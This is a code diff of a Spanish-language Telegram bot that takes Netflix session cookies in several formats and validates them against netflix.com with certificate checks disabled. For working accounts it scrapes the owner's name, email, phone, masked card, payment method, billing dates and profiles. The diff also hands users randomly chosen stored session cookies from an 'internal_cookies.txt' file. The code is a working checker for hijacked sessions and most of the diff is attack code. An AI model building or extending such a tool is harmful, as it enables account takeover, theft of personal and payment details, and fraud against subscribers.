@@ -2,7 +2,7 @@ import os
 import asyncio
 import logging
 import re
-from typing import Dict, Optional, Tuple
+from typing import Dict, Optional, Tuple, List
 import time
 from threading import Thread
 import sys
@@ -63,7 +63,8 @@ COOKIE_NAME_RE = re.compile(
     r"netflix-sans-normal-3-loaded|netflix-sans-bold-3-loaded|pas|"
     r"OptanonAlertBoxClosed|hasSeenCookieDisclosure)\b"
 )
-COOKIE_KV_RE = re.compile(r"^\s*([A-Za-z0-9_\\-]+)\s*=\s*(.+?)\s*$", re.DOTALL)
+# More flexible regex for key=value parsing
+COOKIE_KV_RE = re.compile(r"^([A-Za-z0-9_\-]+)\s*=\s*(.+?)$", re.DOTALL)
 
 
 def _is_json_cookie(text: str) -> bool:
@@ -93,14 +94,11 @@ def _is_netscape_cookie(text: str) -> bool:
         if '\t' in line:
             parts = line.split('\t')
             if len(parts) >= 7:
-                logger.debug(f"Detected tab-delimited Netscape cookie format")
                 return True
         else:
-            # Try space-delimited (more flexible parsing)
+            # Try space-delimited
             parts = line.split()
             if len(parts) >= 7:
-                # Validate that it looks like Netscape format
-                # Format: domain flag path secure expiration name value
                 domain = parts[0]
                 flag = parts[1]
                 path = parts[2]
@@ -108,9 +106,7 @@ def _is_netscape_cookie(text: str) -> bool:
                 try:
                     expiration = int(parts[4])
                     name = parts[5]
-                    # Everything after name is the value
                     if domain.startswith('.') and flag in ['TRUE', 'FALSE'] and path == '/' and secure in ['TRUE', 'FALSE']:
-                        logger.debug(f"Detected space-delimited Netscape cookie format")
                         return True
                 except (ValueError, IndexError):
                     continue
@@ -156,18 +152,15 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
 
         # Determine delimiter (tab or space)
         if '\t' in line:
-            # Tab-delimited format
             parts = line.split('\t')
             delimiter = '\t'
         else:
-            # Space-delimited format (more complex)
             parts = line.split()
             delimiter = ' '
 
         if len(parts) >= 7:
             try:
                 if delimiter == '\t':
-                    # Tab format: domain flag path secure expiration name value
                     domain = parts[0]
                     flag = parts[1]
                     path = parts[2]
@@ -176,7 +169,6 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
                     name = parts[5]
                     value = parts[6]
                 else:
-                    # Space format: domain flag path secure expiration name value...
                     domain = parts[0]
                     flag = parts[1]
                     path = parts[2]
@@ -186,13 +178,9 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
                     except ValueError:
                         continue
                     name = parts[5]
-                    # Everything after position 6 is part of the value (for space-delimited)
-                    # Reconstruct the value from the original line
-                    # Format: domain flag path secure expiration name value
-                    match = re.match(
-                        r'^(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(.+)$',
-                        line
-                    )
+                    
+                    # Robust value extraction for space-delimited
+                    match = re.match(r'^(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(\S+)\s+(.+)$', line)
                     if match:
                         value = match.group(7).strip()
                     else:
@@ -200,20 +188,23 @@ def _extract_netscape_cookies(netscape_str: str) -> Dict[str, str]:
 
                 if name and value:
                     kv[name] = value
-                    logger.debug(f"Extracted cookie: {name}")
-            except (ValueError, IndexError) as e:
-                logger.debug(f"Failed to parse Netscape cookie line: {line}, error: {e}")
+            except (ValueError, IndexError):
                 continue
 
-    logger.info(f"Extracted {len(kv)} cookies from Netscape format")
     return kv
 
 
 def _extract_cookie_kv_pairs(text: str) -> Dict[str, str]:
     cleaned = re.sub(r"(?i)^\s*cookie\s*:\s*", "", text).strip()
-    parts = [p.strip() for p in cleaned.split(";") if p.strip()]
-    if len(parts) == 1 and "\n" in cleaned:
+    
+    # Handle semicolon separated
+    if ";" in cleaned:
+        parts = [p.strip() for p in cleaned.split(";") if p.strip()]
+    elif "\n" in cleaned:
+        # Handle newline separated (Netscape-like without headers)
         parts = [p.strip() for p in cleaned.splitlines() if p.strip()]
+    else:
+        parts = [cleaned]
 
     kv: Dict[str, str] = {}
     for part in parts:
@@ -221,6 +212,9 @@ def _extract_cookie_kv_pairs(text: str) -> Dict[str, str]:
         if m:
             k = m.group(1).strip()
             v = m.group(2).strip()
+            # Clean quotes if present
+            if v.startswith('"') and v.endswith('"'):
+                v = v[1:-1]
             kv[k] = v
 
     return kv
@@ -231,14 +225,14 @@ def _build_cookie_header(cookie_input: str) -> Optional[str]:
 
     logger.info("Attempting to parse cookies...")
 
-    # Try JSON format first
+    # 1. Try JSON format
     if _is_json_cookie(cookie_input):
         logger.info("Detected JSON cookie format")
         kv = _extract_json_cookies(cookie_input)
         if kv:
             return "; ".join([f"{k}={v}" for k, v in kv.items()])
 
-    # Try Netscape format (tab or space delimited)
+    # 2. Try Netscape format
     if _is_netscape_cookie(cookie_input):
         logger.info("Detected Netscape cookie format")
         kv = _extract_netscape_cookies(cookie_input)
@@ -247,22 +241,22 @@ def _build_cookie_header(cookie_input: str) -> Optional[str]:
             logger.info(f"Successfully parsed {len(kv)} cookies from Netscape format")
             return result
 
-    # Try cookie header or key=value format
+    # 3. Try Cookie Header format
     if _looks_like_cookie_header(cookie_input):
         logger.info("Detected Cookie header or key=value format")
         cleaned = re.sub(r"(?i)^\s*cookie\s*:\s*", "", cookie_input).strip()
-        if "=" not in cleaned:
-            return None
-
-        kv = _extract_cookie_kv_pairs(cookie_input)
-        if kv:
-            return "; ".join([f"{k}={v}" for k, v in kv.items()])
-
-        # Return as-is if already in key=value format
+        
+        # If it's just key=value pairs without semicolons but with newlines
+        if "=" in cleaned and ";" not in cleaned:
+             kv = _extract_cookie_kv_pairs(cleaned)
+             if kv:
+                 return "; ".join([f"{k}={v}" for k, v in kv.items()])
+             
+        # Fallback: return as is if it looks like a raw header
         return cleaned
 
-    # Last resort: try to parse as key=value pairs
-    logger.info("Attempting to parse as key=value pairs")
+    # 4. Last resort: Raw key=value pairs
+    logger.info("Attempting to parse as raw key=value pairs")
     kv = _extract_cookie_kv_pairs(cookie_input)
     if kv:
         return "; ".join([f"{k}={v}" for k, v in kv.items()])
@@ -388,15 +382,11 @@ def decode_text(value):
     value = str(value)
 
     try:
-        # Decode \x20, \uXXXX, etc.
         value = codecs.decode(value, "unicode_escape")
     except Exception:
         pass
 
-    # Decode HTML entities
     value = html.unescape(value)
-
-    # Remove any remaining escape sequences
     value = re.sub(r'\\x([0-9A-Fa-f]{2})',
                    lambda m: bytes.fromhex(m.group(1)).decode('latin1'),
                    value)
@@ -435,179 +425,179 @@ def _check_netflix_cookie(cookie_header: str, timeout_s: int = 25) -> Dict[str, 
         "https://www.netflix.com/account/membership",
     ]
 
-    try:
-        resp = None
-        txt = ""
-        for url in urls:
-            try:
-                r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
-                if r.status_code == 200 and "Account" in (r.text or ""):
-                    resp = r
-                    txt = r.text or ""
-                    break
-            except Exception:
-                continue
-
-        if not resp or resp.status_code != 200:
-            return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'}"}
-
-        if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
-            return {"ok": False, "reason": "Redirected to login"}
-
-        def find(pattern: str) -> Optional[str]:
-            m = re.search(pattern, txt)
-            return decode_text(m.group(1)) if m else None
-
-        name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
-        plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
-        plan = plan_raw or None
-        country = (
-            find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
-            or find(r'"countryCode"\s*:\s*"([^"]+)"')
-            or find(r'"currentCountry"\s*:\s*"([^"]+)"')
-        )
-        email = (
-            find(r'"emailAddress"\s*:\s*"([^"]+)"')
-            or find(r'"email"\s*:\s*"([^"]+)"')
-            or find(r'"loginId"\s*:\s*"([^"]+)"')
-        )
-        member_since = find(r'"memberSince":"([^"]+)"')
-        next_billing = (
-            find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
-            or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
-        )
-        plan_price = (
-            find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
-        )
-        payment = (
-            find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
-        )
-        card = (
-            find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
-            or find(r'"displayText"\s*:\s*"([^"]+)"')
-        )
-        phone = (
-            find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
-            or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
-        )
-        phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
-        quality = (
-            find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
-            or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
-        )
-        streams = (
-            find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
-            or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
-        )
-        hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
-        extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
-        email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
-        guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
-
-        status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
-        ms = status_match.group(1) if status_match else None
-
-        is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
-        has_account = ("Account" in txt)
-        if not has_account:
-            return {"ok": False, "reason": "No account data found"}
-
-        profiles: list = []
+    txt = ""
+    resp = None
+    
+    # Try multiple URLs to find the one that loads account data
+    for url in urls:
         try:
-            rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
-            if rp.status_code == 200:
-                profiles = re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
-                if not profiles:
-                    profiles = re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
+            r = session.get(url, headers=headers, timeout=timeout_s, allow_redirects=True, verify=False)
+            if r.status_code == 200 and r.text:
+                # Check if we actually got account data, not just a generic page
+                if "accountOwnerName" in r.text or "firstName" in r.text or "membershipStatus" in r.text:
+                    resp = r
+                    txt = r.text
+                    break
         except Exception:
-            pass
+            continue
 
-        def decode_profile_name(name):
-           try:
-              name = codecs.decode(name, "unicode_escape")
-           except Exception:
-              pass
-           return html.unescape(name)
+    if not resp or resp.status_code != 200:
+        # Fallback: maybe the redirect happened immediately
+        return {"ok": False, "reason": f"HTTP {resp.status_code if resp else 'error'} - No account data found"}
 
-        profiles_str = (
-          ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
-          if profiles else None
-       )
+    if ("login" in (resp.url or "").lower()) or ("signin" in (resp.url or "").lower()):
+        return {"ok": False, "reason": "Redirected to login"}
 
-        return {
-            "ok": True,
-            "premium": str(is_prem),
-            "name": name or "Unknown",
-            "country": country or "Unknown",
-            "plan": plan or "Unknown",
-            "plan_price": plan_price or "Unknown",
-            "member_since": member_since or "Unknown",
-            "next_billing": next_billing or "Unknown",
-            "payment_method": payment or "Unknown",
-            "masked_card": card or "Unknown",
-            "phone": phone or "Unknown",
-            "phone_verified": phone_ver or "Unknown",
-            "video_quality": quality or "Unknown",
-            "max_streams": streams or "Unknown",
-            "on_payment_hold": hold or "Unknown",
-            "extra_member": extra or "Unknown",
-            "email_verified": email_ver or "Unknown",
-            "email": email or "Unknown",
-            "profiles": profiles_str or "Unknown",
-            "user_guid": guid or "Unknown",
-            "membership_status": ms or "Unknown",
-        }
-    except Exception as e:
-        logger.error(f"Error checking netflix cookie: {e}")
-        return {"ok": False, "reason": str(e)}
+    def find(pattern: str) -> Optional[str]:
+        m = re.search(pattern, txt)
+        return decode_text(m.group(1)) if m else None
+
+    # Improved extraction logic focusing on common patterns
+    name = find(r'"accountOwnerName"\s*:\s*"([^"]+)"') or find(r'"firstName"\s*:\s*"([^"]+)"')
+    plan_raw = find(r'localizedPlanName.{1,50}?value":"([^"]+)"') or find(r'"planName"\s*:\s*"([^"]+)"')
+    plan = plan_raw or None
+    country = (
+        find(r'"countryOfSignup"\s*:\s*"([^"]+)"')
+        or find(r'"countryCode"\s*:\s*"([^"]+)"')
+        or find(r'"currentCountry"\s*:\s*"([^"]+)"')
+    )
+    email = (
+        find(r'"emailAddress"\s*:\s*"([^"]+)"')
+        or find(r'"email"\s*:\s*"([^"]+)"')
+        or find(r'"loginId"\s*:\s*"([^"]+)"')
+    )
+    member_since = find(r'"memberSince":"([^"]+)"')
+    next_billing = (
+        find(r'"nextBillingDate":\{[^}]*"date":"([^T"]+)"')
+        or find(r'"nextBilling"[^}]*"value":"([^"]+)"')
+    )
+    plan_price = (
+        find(r'"planPrice":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"formattedPlanPrice"\s*:\s*"([^"]+)"')
+    )
+    payment = (
+        find(r'"paymentMethod":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"paymentMethodType"\s*:\s*"([^"]+)"')
+    )
+    card = (
+        find(r'"paymentCardDisplayString"\s*:\s*"([^"]+)"')
+        or find(r'"displayText"\s*:\s*"([^"]+)"')
+    )
+    phone = (
+        find(r'"phoneNumberDigits":\{[^}]*"value":"([^"]+)"')
+        or find(r'"phoneNumber"\s*:\s*"([^"]+)"')
+    )
+    phone_ver = "Yes" if re.search(r'"isVerified":true', txt) else "No" if re.search(r'"isVerified":false', txt) else None
+    quality = (
+        find(r'"videoQuality":\{"fieldType":"String","value":"([^"]+)"')
+        or find(r'"maxVideoQuality"\s*:\s*"([^"]+)"')
+    )
+    streams = (
+        find(r'"maxStreams":\{"fieldType":"Numeric","value":([0-9]+)')
+        or find(r'"maxStreams"\s*:\s*"?([0-9]+)"?')
+    )
+    hold = "Yes" if re.search(r'"isUserOnHold":true', txt) else "No" if re.search(r'"isUserOnHold":false', txt) else None
+    extra = "Yes" if re.search(r'"showExtraMemberSection":\{"fieldType":"Boolean","value":true', txt) else "No" if re.search(r'"showExtraMemberSection"', txt) else None
+    email_ver = "Yes" if re.search(r'"emailVerified"\s*:\s*true', txt) else "No" if re.search(r'"emailVerified"\s*:\s*false', txt) else None
+    guid = find(r'"userGuid":\s*"([^"]+)"') or find(r'"ownerGuid":\s*"([^"]+)"')
+
+    status_match = re.search(r'"membershipStatus":\s*"([^"]+)"', txt)
+    ms = status_match.group(1) if status_match else None
+
+    is_prem = ms == "CURRENT_MEMBER" if ms else bool(plan and "free" not in str(plan).lower())
+    
+    profiles: list = []
+    try:
+        rp = session.get("https://www.netflix.com/ManageProfiles", timeout=15, verify=False)
+        if rp.status_code == 200:
+            # Try to find profiles in the initial script data too
+            profiles += re.findall(r'"profileName"\s*:\s*"([^"]+)"', rp.text or "")
+            if not profiles:
+                profiles += re.findall(r'"displayName"\s*:\s*"([^"]+)"', rp.text or "")
+            if not profiles:
+                profiles += re.findall(r'"name"\s*:\s*"([^"]+)"', rp.text or "")
+    except Exception:
+        pass
+
+    def decode_profile_name(name):
+       try:
+          name = codecs.decode(name, "unicode_escape")
+       except Exception:
+          pass
+       return html.unescape(name)
+
+    profiles_str = (
+      ", ".join(decode_profile_name(_scrub_text(p)) for p in profiles)
+      if profiles else None
+   )
+
+    return {
+        "ok": True,
+        "premium": str(is_prem),
+        "name": name or "Unknown",
+        "country": country or "Unknown",
+        "plan": plan or "Unknown",
+        "plan_price": plan_price or "Unknown",
+        "member_since": member_since or "Unknown",
+        "next_billing": next_billing or "Unknown",
+        "payment_method": payment or "Unknown",
+        "masked_card": card or "Unknown",
+        "phone": phone or "Unknown",
+        "phone_verified": phone_ver or "Unknown",
+        "video_quality": quality or "Unknown",
+        "max_streams": streams or "Unknown",
+        "on_payment_hold": hold or "Unknown",
+        "extra_member": extra or "Unknown",
+        "email_verified": email_ver or "Unknown",
+        "email": email or "Unknown",
+        "profiles": profiles_str or "Unknown",
+        "user_guid": guid or "Unknown",
+        "membership_status": ms or "Unknown",
+    }
 
 
-# --- NUEVA FUNCIÓN PARA COOKIES INTERNAS ---
+# --- NUEVA FUNCIÓN PARA COOKIES INTERNAS (Más robusta) ---
 def _load_internal_cookies():
     """Carga las cookies internas y devuelve una aleatoria con NetflixId y SecureNetflixId"""
     try:
         with open('internal_cookies.txt', 'r') as f:
             content = f.read()
-        
+
         # Dividir por bloques [ ... ]
         blocks = re.split(r'\[|\]', content)[1:]  # Ignorar el primer elemento vacío
-        
+
         valid_blocks = []
         for block in blocks:
             if not block.strip():
                 continue
-            
+
             lines = block.strip().split('\n')
-            
+
             # Buscar NetflixId y SecureNetflixId en este bloque
             netflix_id = None
             secure_netflix_id = None
-            
+
             for line in lines:
                 parts = line.split()
                 if len(parts) >= 7:
                     cookie_name = parts[5]
                     cookie_value = parts[6]
-                    
+
                     if cookie_name == 'NetflixId':
                         netflix_id = cookie_value
                     elif cookie_name == 'SecureNetflixId':
                         secure_netflix_id = cookie_value
-            
+
             # Si tiene ambas cookies, es un bloque válido
             if netflix_id and secure_netflix_id:
                 valid_blocks.append(f"NetflixId={netflix_id}; SecureNetflixId={secure_netflix_id}")
-        
+
         if valid_blocks:
             return random.choice(valid_blocks)
-    
+
     except FileNotFoundError:
         pass
-    
+
     return None
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -615,7 +605,7 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         [InlineKeyboardButton("Ver Información", callback_data='info')],
         [InlineKeyboardButton("Soporte", url='t.me/AXELMOLINA123345')]
     ]
-    
+
     # Verificar si existen cookies internas para mostrar el botón
     internal_cookies_content = _load_internal_cookies()
     if internal_cookies_content:
@@ -640,18 +630,18 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif query.data == 'internal_check':
         # 1. Leer las cookies internas
         raw_cookies = _load_internal_cookies()
-        
+
         if not raw_cookies:
             await query.edit_message_text("❌ No se encontró el archivo de cookies internas.")
             return
 
         msg = await query.edit_message_text("🔎 Usando cookie interna de respaldo...")
-        
+
         loop = asyncio.get_running_loop()
-        
+
         # 2. Construir el header usando la lógica existente
         cookie_header = _build_cookie_header(raw_cookies)
-        
+
         if not cookie_header:
             await msg.edit_text("❌ Error parseando las cookies internas.")
             return
@@ -683,9 +673,9 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 "🍿<b>QUÉ LO DISFRUTES MUCHO! 😎</b>"
             )
             # --------------------------------------
-            
+
             caption_text = acct_html
-            
+
             try:
                 await msg.reply_photo(
                     photo="https://imgur.com/a/y86wTwb",
@@ -755,7 +745,7 @@ async def handle_cookie_text(update: Update, context: ContextTypes.DEFAULT_TYPE)
             IMAGE_URL = "https://imgur.com/a/y86wTwb"
             # ---------------------------------------
 
-            status_line = "Verificación: La API de tokens devolvió un nftoken válido."
+            status_line = "✅ Verificación exitosa: Token generado correctamente."
 
             acct_html = (
                 "<b>Detalles de la cuenta:</b>\n"
@@ -849,6 +839,11 @@ def run_bot_in_thread():
         logger.error(f"❌ Bot error: {e}", exc_info=True)
         application = None
     finally:
+        # Cleanup loop properly
+        try:
+            loop.close()
+        except:
+            pass
         logger.info("🛑 Bot stopped")
 
 
